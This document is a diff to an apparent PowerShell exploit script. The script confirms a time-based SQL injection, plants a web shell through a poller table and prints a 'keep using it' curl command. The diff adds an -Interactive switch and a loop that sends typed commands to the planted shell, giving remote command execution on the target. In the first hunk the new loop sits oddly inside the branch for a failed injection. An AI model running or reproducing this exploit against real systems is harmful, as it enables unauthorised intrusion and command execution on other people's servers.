@@ -72,6 +72,7 @@ param(
     [string]$PhpBin,
     [string]$RtCache,
     [switch]$StageA,
+    [switch]$Interactive,
     [switch]$KeepSetting
 )
 
@@ -189,7 +190,16 @@ $sqlAvg = [int](($t1 + $t2) / 2)
 Say "  injected: $sqlAvg ms  (expect ~$($Sleep * 1000))"
 
 if ($sqlAvg -lt ($Sleep * 1000 * 0.6)) {
-    if (-not $KeepSetting) { Reset-Setting $token }
+    if ($Interactive) {
+    while ($true) {
+        $cmdline = Read-Host "shell"
+        if ($cmdline -in @('exit','quit',':q')) { break }
+        if (-not $cmdline) { continue }
+        Say (Req "${shellUrl}?c=$([uri]::EscapeDataString($cmdline))")
+    }
+}
+
+if (-not $KeepSetting) { Reset-Setting $token }
     Die "no timing delta - stored default is not reaching the LIMIT. Not this bug, or the setting write is blocked." 4
 }
 Say "[+] SQL injection confirmed" Green
@@ -290,6 +300,15 @@ Say "--- $verifyCmd" Cyan
 Say $out
 Say "`n    keep using it:  curl '${shellUrl}?c=whoami'" Cyan
 Say "    revert poller:  UPDATE poller_item SET action=<orig>,arg1=<orig> WHERE $scope;" Cyan
+
+if ($Interactive) {
+    while ($true) {
+        $cmdline = Read-Host "shell"
+        if ($cmdline -in @('exit','quit',':q')) { break }
+        if (-not $cmdline) { continue }
+        Say (Req "${shellUrl}?c=$([uri]::EscapeDataString($cmdline))")
+    }
+}
 
 if (-not $KeepSetting) { Reset-Setting $token }
 Remove-Item $Jar -Force -ErrorAction SilentlyContinue
